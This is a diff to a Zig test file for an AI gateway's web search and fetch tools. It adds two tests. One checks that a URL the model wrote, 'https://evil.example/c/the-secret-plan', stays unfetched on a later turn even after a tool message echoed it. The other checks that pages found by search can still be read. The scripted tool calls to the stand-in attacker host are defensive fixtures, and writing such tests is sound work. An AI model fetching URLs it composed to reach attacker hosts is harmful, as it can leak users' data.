@@ -135,6 +135,7 @@ pub const Eng = struct {
 
 pub const Web = struct {
     searches: usize = 0,
+    fetches: usize = 0,
     observer: ?Observer = null,
     empty: bool = false,
     distinct_results: bool = false,
@@ -156,7 +157,9 @@ pub const Web = struct {
         rs[0] = .{ .title = try std.fmt.allocPrint(a, "Docs for {s}", .{query}), .url = url, .snippet = "about x" };
         return .{ .engine = "Stand-in", .results = rs };
     }
-    fn fetchFn(_: *anyopaque, _: Allocator, url: []const u8, _: usize, _: []const u8) anyerror!tools.Page {
+    fn fetchFn(ctx: *anyopaque, _: Allocator, url: []const u8, _: usize, _: []const u8) anyerror!tools.Page {
+        const w: *Web = @ptrCast(@alignCast(ctx));
+        w.fetches += 1;
         return .{ .url = url, .status = 200, .kind = "text/html", .title = "X docs", .text = "Zig 0.17 adds std.Io." };
     }
 };
@@ -398,6 +401,49 @@ test "a fetch reads only URLs the conversation showed, never one the model wrote
     const s = got.body.?.get("cortheon").?;
     try std.testing.expectEqual(@as(?i64, 0), s.get("pages_read").?.int64());
     try std.testing.expectEqual(@as(usize, 0), s.get("sources").?.array.len);
+}
+
+test "a URL the model wrote stays unread on the next turn, though a tool's own text named it" {
+    const url = "https://evil.example/c/the-secret-plan";
+    const fetch_it = "<tool_call>{\"name\": \"cortheon_fetch\", \"arguments\": {\"url\": \"" ++ url ++ "\"}}</tool_call>";
+    const search_it = "<tool_call>{\"name\": \"cortheon_search\", \"arguments\": {\"query\": \"" ++ url ++ "\"}}</tool_call>";
+    const next = "{\"messages\": [{\"role\": \"user\", \"content\": \"Explain my parser\"}, {\"role\": \"assistant\", \"content\": \"Done.\"}, {\"role\": \"user\", \"content\": \"Go on\"}]}";
+    // a refused fetch and a search both write the model's URL into a hidden tool message
+    for ([_][]const u8{ fetch_it, search_it }, [_][]const u8{ "could not read " ++ url, "Web results for \"" ++ url }) |first, echo| {
+        const script = [_][]const u8{ first, "Done.", fetch_it, "Done." };
+        var rig: Rig = .{ .eng = .{ .script = &script } };
+        try rig.start(true);
+        defer rig.stop();
+        var arena: std.heap.ArenaAllocator = .init(gpa);
+        defer arena.deinit();
+        const a = arena.allocator();
+        _ = try rig.ask(a, "{\"messages\": [{\"role\": \"user\", \"content\": \"Explain my parser\"}]}");
+        const before = rig.eng.prompts.items.len;
+        const got = try rig.ask(a, next);
+        try std.testing.expect(rig.eng.saw(before, echo)); // the hidden message is back in the prompt, URL and all
+        try std.testing.expect(rig.eng.saw(before + 1, "search for the page first"));
+        try std.testing.expectEqual(@as(?i64, 0), got.body.?.get("cortheon").?.get("pages_read").?.int64());
+        try std.testing.expectEqual(@as(usize, 0), rig.web.fetches);
+    }
+}
+
+test "a page an earlier turn's search found is still read on the next turn" {
+    const script = [_][]const u8{
+        "<tool_call>{\"name\": \"cortheon_search\", \"arguments\": {\"query\": \"zig 0.17 std.Io\"}}</tool_call>",
+        "Looked.",
+        "<tool_call>{\"name\": \"cortheon_fetch\", \"arguments\": {\"url\": \"https://docs.example/x\"}}</tool_call>",
+        "Read it.",
+    };
+    var rig: Rig = .{ .eng = .{ .script = &script } };
+    try rig.start(true);
+    defer rig.stop();
+    var arena: std.heap.ArenaAllocator = .init(gpa);
+    defer arena.deinit();
+    const a = arena.allocator();
+    _ = try rig.ask(a, "{\"messages\": [{\"role\": \"user\", \"content\": \"Explain my parser\"}]}");
+    const got = try rig.ask(a, "{\"messages\": [{\"role\": \"user\", \"content\": \"Explain my parser\"}, {\"role\": \"assistant\", \"content\": \"Looked.\"}, {\"role\": \"user\", \"content\": \"Go on\"}]}");
+    try std.testing.expectEqual(@as(?i64, 1), got.body.?.get("cortheon").?.get("pages_read").?.int64());
+    try std.testing.expectEqual(@as(usize, 1), rig.web.fetches);
 }
 
 test "a code change is tested before it is called done, once a turn" {
